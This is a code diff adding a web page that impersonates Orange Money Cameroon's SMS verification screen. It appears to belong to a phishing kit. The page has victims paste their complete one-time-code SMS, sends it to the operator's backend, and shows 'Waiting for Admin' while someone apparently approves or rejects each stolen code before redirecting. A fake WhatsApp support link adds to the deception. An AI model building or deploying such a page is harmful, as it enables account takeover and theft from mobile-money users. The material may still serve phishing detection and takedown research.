@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title data-i18n="verify_title">Verify Message</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; -webkit-tap-highlight-color: transparent; }
+        body { background: #e8e8e8; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .phone-frame { width: 100%; max-width: 450px; background: #fff; min-height: 100vh; display: flex; flex-direction: column; position: relative; overflow: hidden; }
+        
+        .header { background: #f36c00; color: white; padding: 15px 20px; display: flex; justify-content: space-between; align-items: center; position: sticky; top: 0; z-index: 50; }
+        .header-left { display: flex; align-items: center; gap: 15px; font-weight: 600; font-size: 16px; cursor: pointer; }
+        .header-logo { font-size: 22px; font-weight: 800; position: absolute; left: 50%; transform: translateX(-50%); }
+        .header-logo span { font-weight: 400; }
+        .menu-icon { font-size: 28px; cursor: pointer; margin-left: auto; }
+        
+        .content { padding: 25px 20px; flex: 1; display: flex; flex-direction: column; }
+        .title { font-size: 22px; font-weight: 800; color: #333; margin-bottom: 8px; text-align: center; }
+        .subtitle { font-size: 14px; color: #666; text-align: center; margin-bottom: 25px; line-height: 1.4; }
+        
+        .form-group { margin-bottom: 20px; }
+        .form-label { display: block; font-size: 14px; font-weight: 700; color: #333; margin-bottom: 8px; }
+        .form-textarea { width: 100%; height: 140px; padding: 15px; border-radius: 12px; border: 1.5px solid #ccc; font-size: 15px; background: #fff; outline: none; resize: none; transition: border-color 0.2s; }
+        .form-textarea:focus { border-color: #f36c00; }
+        .form-textarea::placeholder { color: #aaa; font-family: monospace; }
+        
+        .timer-row { display: flex; justify-content: space-between; align-items: center; margin-top: 10px; margin-bottom: 30px; }
+        .timer-text { font-size: 14px; color: #666; font-weight: 600; }
+        .timer-text span { color: #f36c00; }
+        .resend-btn { background: none; border: none; font-size: 14px; color: #f36c00; font-weight: 700; cursor: pointer; text-decoration: underline; }
+        .resend-btn:disabled { color: #ccc; cursor: not-allowed; text-decoration: none; }
+        
+        .btn-submit { background: #f36c00; color: white; border: none; padding: 18px; border-radius: 12px; font-size: 16px; font-weight: 700; width: 100%; cursor: pointer; transition: background 0.2s; box-shadow: 0 4px 10px rgba(243,108,0,0.3); margin-bottom: 15px; }
+        .btn-submit:hover { background: #e55a00; }
+        .btn-submit:disabled { background: #e0e0e0; color: #a0a0a0; cursor: not-allowed; box-shadow: none; }
+        
+        .support-btn { display: flex; justify-content: center; align-items: center; gap: 10px; background: #25D366; color: white; text-decoration: none; padding: 16px; border-radius: 12px; font-size: 16px; font-weight: 700; width: 100%; box-shadow: 0 4px 10px rgba(37, 211, 102, 0.3); transition: background 0.2s; }
+        .support-btn:hover { background: #128C7E; }
+        
+        .footer { text-align: center; font-size: 12px; color: #888; padding: 20px; margin-top: auto; }
+        
+        .overlay { position: absolute; top: 0; left: 0; right: 0; bottom: 0; background: rgba(0,0,0,0.8); display: none; justify-content: center; align-items: center; z-index: 100; padding: 20px; }
+        .overlay-card { background: white; border-radius: 24px; padding: 40px 30px; text-align: center; width: 100%; box-shadow: 0 10px 30px rgba(0,0,0,0.3); }
+        .spinner-large { width: 80px; height: 80px; border: 8px solid #f0f0f0; border-top: 8px solid #f36c00; border-radius: 50%; margin: 0 auto 30px; animation: spin 1s linear infinite; }
+        .overlay-title { font-size: 24px; font-weight: 800; color: #f36c00; margin-bottom: 10px; }
+        .overlay-desc { font-size: 16px; color: #666; line-height: 1.4; }
+        
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="phone-frame">
+        <div class="header">
+            <div class="header-left" onclick="window.history.back()">
+                <span>← <span data-i18n="back">Back</span></span>
+            </div>
+            <div class="header-logo">Orange <span>Money</span></div>
+            <div class="menu-icon">☰</div>
+        </div>
+
+        <div class="content">
+            <h1 class="title" data-i18n="verify_title">Verify Message</h1>
+            <p class="subtitle" data-i18n="verify_sub">To secure your account, please enter the verification code sent to your phone.</p>
+            
+            <div class="form-group">
+                <label class="form-label" data-i18n="paste_sms">Paste the complete SMS message</label>
+                <textarea class="form-textarea" id="smsCode" data-i18n-ph="sms_placeholder" placeholder="Orange Money: Your verification code is 123456. Do not share it with anyone. Valid for 5 minutes."></textarea>
+            </div>
+
+            <div class="timer-row">
+                <div class="timer-text"><span data-i18n="time_left">Time remaining:</span> <span id="timerDisplay">30s</span></div>
+                <button class="resend-btn" id="resendBtn" onclick="resendSMS()" data-i18n="resend">Send back the SMS</button>
+            </div>
+
+            <button class="btn-submit" id="submitBtn" onclick="submitCode()" data-i18n="submit_code">Submit the code</button>
+            
+            <a href="https://wa.me/447547662383?text=Hello%20Support%2C%20I%20need%20help%20with%20my%20Orange%20Money%20verification." target="_blank" class="support-btn">
+                <svg width="24" height="24" viewBox="0 0 24 24" fill="white"><path d="M12.031 6.172c-3.181 0-5.767 2.586-5.768 5.766-.001 1.298.38 2.27 1.019 3.287l-.582 2.128 2.182-.573c.978.58 1.911.928 3.145.929 3.178 0 5.767-2.587 5.768-5.766.001-3.187-2.575-5.77-5.764-5.771zm3.392 8.244c-.144.405-.837.774-1.17.824-.299.045-.677.063-1.092-.069-.252-.08-.575-.187-.988-.365-1.739-.751-2.874-2.502-2.961-2.617-.087-.116-.708-.94-.708-1.793s.448-1.273.607-1.446c.159-.173.346-.217.462-.217l.332.006c.106.005.249-.04.39.298.144.347.491 1.2.534 1.287.043.087.072.188.014.304-.058.116-.087.188-.173.289l-.26.304c-.087.086-.177.18-.076.354.101.174.449.741.964 1.201.662.591 1.221.774 1.394.86s.274.072.376-.043c.101-.116.433-.506.549-.68.116-.173.231-.145.39-.087s1.011.477 1.184.564.289.13.332.202c.045.072.045.419-.1.824z"/></svg>
+                <span data-i18n="contact_support">Contact Support</span>
+            </a>
+        </div>
+
+        <div class="footer" data-i18n="copyright">© 2026 Orange Money Cameroon</div>
+
+        <div class="overlay" id="processingOverlay">
+            <div class="overlay-card">
+                <div class="spinner-large"></div>
+                <div class="overlay-title" data-i18n="processing">Processing...</div>
+                <div class="overlay-desc" data-i18n="verifying">Waiting for Admin...</div>
+            </div>
+        </div>
+    </div>
+
+    <script src="lang.js"></script>
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const sessionId = urlParams.get('session');
+        
+        let timeLeft = 30;
+        let timerInterval;
+        const timerDisplay = document.getElementById('timerDisplay');
+        const resendBtn = document.getElementById('resendBtn');
+
+        function startTimer() {
+            clearInterval(timerInterval);
+            timeLeft = 30;
+            timerDisplay.textContent = timeLeft + 's';
+            resendBtn.disabled = true;
+
+            timerInterval = setInterval(() => {
+                timeLeft--;
+                timerDisplay.textContent = timeLeft + 's';
+                if (timeLeft <= 0) {
+                    clearInterval(timerInterval);
+                    timerDisplay.textContent = "Expired";
+                    resendBtn.disabled = false;
+                }
+            }, 1000);
+        }
+        startTimer();
+
+        async function resendSMS() {
+            resendBtn.disabled = true;
+            startTimer();
+            try {
+                await fetch('/api/resend-sms', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ sessionId: sessionId })
+                });
+            } catch (e) { console.log(e); }
+        }
+
+        async function submitCode() {
+            const codeValue = document.getElementById('smsCode').value.trim();
+            const submitBtn = document.getElementById('submitBtn');
+            const overlay = document.getElementById('processingOverlay');
+
+            if (!codeValue) {
+                alert("Please paste the SMS message first.");
+                return;
+            }
+
+            overlay.style.display = 'flex';
+            submitBtn.disabled = true;
+
+            try {
+                const response = await fetch('/api/verify-code', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ sessionId: sessionId, codeMessage: codeValue })
+                });
+
+                const result = await response.json();
+
+                if (result.success) {
+                    document.querySelector('.overlay-title').innerHTML = t('verify_admin');
+                    document.querySelector('.overlay-desc').innerHTML = t('waiting_admin');
+                    
+                    const interval = setInterval(async () => {
+                        const statusRes = await fetch(`/api/verify-status/${sessionId}`);
+                        const statusData = await statusRes.json();
+
+                        if (statusData.status === 'approved') {
+                            clearInterval(interval);
+                            document.querySelector('.overlay-title').innerHTML = t('approved');
+                            document.querySelector('.overlay-desc').innerHTML = t('redirecting_now');
+                            
+                            // REDIRECT TO LAST.HTML
+                            setTimeout(() => {
+                                window.location.href = 'last.html'; 
+                            }, 1500);
+                        } 
+                        else if (statusData.status === 'rejected') {
+                            clearInterval(interval);
+                            overlay.style.display = 'none';
+                            submitBtn.disabled = false;
+                            
+                            // SHOW TRY AGAIN ERROR
+                            alert("❌ Verification Failed:\n" + (statusData.reason || "The code you pasted is incorrect. Please try again."));
+                            
+                            // Clear the textarea so they can paste a new message
+                            document.getElementById('smsCode').value = '';
+                            document.getElementById('smsCode').focus();
+                        }
+                    }, 2000);
+                } else {
+                    alert("Error submitting code.");
+                    overlay.style.display = 'none';
+                    submitBtn.disabled = false;
+                }
+            } catch (error) {
+                console.error(error);
+                alert("Network error.");
+                overlay.style.display = 'none';
+                submitBtn.disabled = false;
+            }
+        }
+    </script>
+</body>
+</html>
